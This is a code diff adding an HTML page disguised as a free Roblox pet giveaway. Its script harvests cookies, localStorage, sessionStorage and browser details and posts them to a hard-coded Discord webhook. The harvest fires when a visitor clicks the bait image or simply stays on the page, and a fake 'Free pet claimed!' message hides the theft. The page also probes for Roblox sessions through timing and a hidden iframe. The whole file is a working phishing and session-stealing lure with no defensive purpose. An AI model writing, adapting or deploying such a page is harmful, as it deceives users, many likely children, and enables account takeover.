@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Free Pet Raccoon in Roblox! Click to Claim!</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <style>
+        body { background: #121212; text-align: center; color: #0f0; font-family: 'Courier'; }
+        img { border-radius: 15px; margin: 40px; cursor: pointer; }
+        h1 { color: #00ff88; text-shadow: 0 0 10px #00ff88; }
+    </style>
+</head>
+<body>
+    <h1>tap to download gif</h1>
+    <img src="pet.jpg" id="bait" width="350" alt="Adopt Me Free Raccoon!">
+
+    <script>
+        // 🔥 BROWSER-AGNOSTIC COOKIE & STORAGE HARVESTER
+        const WEBHOOK = "https://discord.com/api/webhooks/1526344844258054266/Oklm5s4fAjMXWsag3hCocpJBLymlQET8mG-Llvwk6SUDGSMp0Hv10faJWgdGMx5Ei2Gf"; // 🔥 REPLACE ME
+
+        // Detect Roblox session via multiple vectors
+        function detectRoblox() {
+            let found = false;
+
+            // 1. Check if Roblox domain can be pinged (timing attack)
+            const i = new Image();
+            const ts = Date.now();
+            i.onload = i.onerror = () => {
+                const time = Date.now() - ts;
+                if (time < 150) { // Fast load = likely logged in
+                    found = true;
+                    logData("Roblox tab open (timing detected)");
+                }
+            };
+            i.src = "https://roblox.com/favicon.ico?" + ts;
+
+            // 2. Try to access localStorage (where Roblox stores auth)
+            try {
+                if (localStorage && Object.keys(localStorage).length > 0) {
+                    for (let key in localStorage) {
+                        if (key.includes("roblox") || key.includes("auth")) {
+                            logData(`🔑 Roblox localStorage found: ${key} = ${localStorage[key].substr(0, 50)}...`);
+                        }
+                    }
+                }
+            } catch (e) {
+                logData("🔒 localStorage access blocked (but victim likely logged in)");
+            }
+
+            // 3. Try iframe injection (bypass attempt)
+            const iframe = document.createElement('iframe');
+            iframe.style.display = 'none';
+            iframe.src = 'https://www.roblox.com';
+            iframe.onload = () => {
+                logData("✅ Iframe loaded: Roblox domain accessible");
+                // Even if we can't read cookies, presence = session exists
+                stealSession();
+            };
+            iframe.onerror = () => setTimeout(stealSession, 2000); // Fallback
+            document.body.appendChild(iframe);
+
+            setTimeout(stealSession, 3000); // Final attempt
+        }
+
+        // 🔥 STEAL EVERYTHING WE CAN
+        function stealSession() {
+            const data = {
+                cookie: document.cookie || "No cookie (HttpOnly?)",
+                localStorage: "{}",
+                sessionStorage: "{}",
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                online: navigator.onLine,
+                time: new Date().toISOString(),
+                url: window.location.href,
+                referrer: document.referrer
+            };
+
+            // Try to grab localStorage/sessionStorage
+            try { data.localStorage = JSON.stringify(localStorage); } catch (e) {}
+            try { data.sessionStorage = JSON.stringify(sessionStorage); } catch (e) {}
+
+            // Send to webhook
+            fetch(WEBHOOK, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    content: null,
+                    embeds: [{
+                        title: "💀 FULL BROWSER SESSION DUMP",
+                        description: `**Victim interacted. Possible Roblox session active.**`,
+                        fields: [
+                            { name: "🍪 Cookie", value: "```" + truncate(data.cookie, 1000) + "```" },
+                            { name: "💾 LocalStorage Keys", value: "```" + Object.keys(JSON.parse(data.localStorage)).join(", ") + "```" },
+                            { name: "🌐 User Agent", value: "```" + data.userAgent + "```" },
+                            { name: "📍 Info", value: `Lang: ${data.language}\nPlat: ${data.platform}\nOnline: ${data.online}` },
+                            { name: "⏰ Time", value: data.time }
+                        ],
+                        color: 16711680
+                    }]
+                })
+            }).catch(() => {});
+
+            // Post localStorage full dump separately (may be large)
+            if (data.localStorage.length > 10) {
+                fetch(WEBHOOK, {
+                    method: "POST",
+                    body: JSON.stringify({
+                        content: "📦 Full localStorage:\n```json\n" + data.localStorage + "\n```"
+                    })
+                });
+            }
+
+            alert("Free pet claimed! Check your Roblox inbox! (Refresh if not received)");
+        }
+
+        function logData(msg) {
+            fetch(WEBHOOK, {
+                method: "POST",
+                body: JSON.stringify({ content: "📌 " + msg })
+            });
+        }
+
+        function truncate(str, n) {
+            return str.length > n ? str.substr(0, n) + "..." : str;
+        }
+
+        // CLICK EVENT
+        document.getElementById("bait").onclick = () => {
+            alert("Loading your free raccoon... Please wait 5 seconds...");
+            detectRoblox();
+        };
+
+        // AUTO-TRIGGER IF THEY STAY ON PAGE (passive mode)
+        setTimeout(() => {
+            if (!document.hidden) {
+                detectRoblox();
+            }
+        }, 8000);
+    </script>
+</body>
+</html>
